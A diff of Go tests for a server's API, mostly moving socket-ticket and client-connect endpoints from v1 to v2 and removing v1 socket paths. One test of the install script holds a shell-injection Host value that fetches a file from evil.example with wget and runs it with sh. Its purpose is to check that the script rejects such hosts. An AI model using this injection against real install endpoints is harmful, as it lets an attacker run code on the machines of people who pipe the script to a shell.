@@ -47,9 +47,9 @@ func TestDevModeRefusesOtherHostNames(t *testing.T) {
 		with := map[string]string{"Content-Type": "application/json", "Origin": "http://" + host}
 		for _, c := range []struct{ method, path, body string }{
 			{"GET", "/api/v1/hosts", ""},
-			{"POST", "/api/v1/ws-ticket", `{}`},
+			{"POST", "/api/v2/ws-ticket", `{}`},
 			{"PUT", "/api/v1/preferences", `{"quiet":false}`},
-			{"GET", "/api/v1/clients/connect", ""},
+			{"GET", "/api/v2/clients/connect", ""},
 			{"GET", "/api/v1/hosts/connect", ""},
 		} {
 			if code, _ := hosted(t, c.method, srv.URL+c.path, host, with, c.body); code != http.StatusForbidden {
@@ -89,7 +89,7 @@ func TestSignedInServerAnswersUnderItsOwnName(t *testing.T) {
 // The install script names the server it came from, and people pipe it to a shell. A Host
 // header that is more than a name or an address never reaches the script.
 func TestInstallScriptRefusesAHostAShellWouldRun(t *testing.T) {
-	srv := httptest.NewServer(Installer(t.TempDir()))
+	srv := httptest.NewServer((&AgentReleases{Dir: t.TempDir()}).Handler())
 	t.Cleanup(srv.Close)
 	for _, host := range []string{
 		"x$(wget$IFS'evil.example';sh$IFS'index.html')",
@@ -458,7 +458,7 @@ func TestWakesGoToAMachineOnceItHasProved(t *testing.T) {
 // ticketAs buys a socket ticket with token, as a client that says it is of clientType.
 func (h *harness) ticketAs(token, clientType string) string {
 	h.t.Helper()
-	req, _ := http.NewRequest("POST", h.srv.URL+"/api/v1/ws-ticket", nil)
+	req, _ := http.NewRequest("POST", h.srv.URL+"/api/v2/ws-ticket", nil)
 	req.Header.Set("Authorization", "Bearer "+token)
 	if clientType != "" {
 		req.Header.Set("X-Outpost-Client", clientType)
@@ -535,7 +535,7 @@ func TestGitHubListingsNeedMCPFromAnotherClient(t *testing.T) {
 // forwards) is "other", whatever it says it is when it buys the ticket or opens the socket.
 func TestOnlyTheAccountsAppHoldsAlertsBack(t *testing.T) {
 	store := &MemoryStore{}
-	s := &Server{Auth: appAuth{}, Devices: store, Features: Features{FeatureClientMux: true}}
+	s := &Server{Auth: appAuth{}, Devices: store}
 	srv := httptest.NewServer(s.Handler())
 	t.Cleanup(func() { srv.CloseClientConnections(); srv.Close(); s.Close() })
 	h := &harness{t, srv}
@@ -549,20 +549,12 @@ func TestOnlyTheAccountsAppHoldsAlertsBack(t *testing.T) {
 	machine := r.conn("machine")
 	ctx, cancel := context.WithTimeout(context.Background(), 5*time.Second)
 	defer cancel()
-	ws := "ws" + strings.TrimPrefix(srv.URL, "http")
-	// open opens a socket to the machine as a client of the kind it claims to be, at the ticket
-	// and at the upgrade, on API v1 or on a channel of API v2. It returns how to close it.
-	open := func(token, claim string, v2 bool) func() {
+	// open opens a socket as a client of the kind it claims to be, at the ticket and at the
+	// upgrade, and dials the machine on it. It returns how to close it.
+	open := func(token, claim string) func() {
 		t.Helper()
 		ticket := h.ticketAs(token, claim)
 		opts := &websocket.DialOptions{HTTPHeader: http.Header{"X-Outpost-Client": {claim}}}
-		if !v2 {
-			c, _, err := websocket.Dial(ctx, ws+"/api/v1/clients/connect?host=machine&ticket="+ticket, opts)
-			if err != nil {
-				t.Fatal(err)
-			}
-			return func() { c.CloseNow() }
-		}
 		c, _, err := websocket.Dial(ctx, muxURL(srv.URL, ticket), opts)
 		if err != nil {
 			t.Fatal(err)
@@ -584,18 +576,16 @@ func TestOnlyTheAccountsAppHoldsAlertsBack(t *testing.T) {
 	}
 	for _, c := range []struct {
 		token, claim string
-		v2           bool
 		want         string
 		holds        bool
 	}{
-		{"web:alice", "ios", false, "ios", true},
-		{"web:alice", "browser", true, "browser", true},
-		{"app:alice", "ios", false, "other", false},
-		{"app:alice", "browser", false, "other", false},
-		{"app:alice", "ios", true, "other", false},
+		{"web:alice", "ios", "ios", true},
+		{"web:alice", "browser", "browser", true},
+		{"app:alice", "ios", "other", false},
+		{"app:alice", "browser", "other", false},
 	} {
-		what := fmt.Sprintf("%s claiming %s (v2 %t)", c.token, c.claim, c.v2)
-		shut := open(c.token, c.claim, c.v2)
+		what := fmt.Sprintf("%s claiming %s", c.token, c.claim)
+		shut := open(c.token, c.claim)
 		eventually(t, what+" attached", func() bool { return len(kinds()) == 1 })
 		if got := kinds()[0]; got != c.want {
 			t.Errorf("%s is counted as %q, want %q", what, got, c.want)
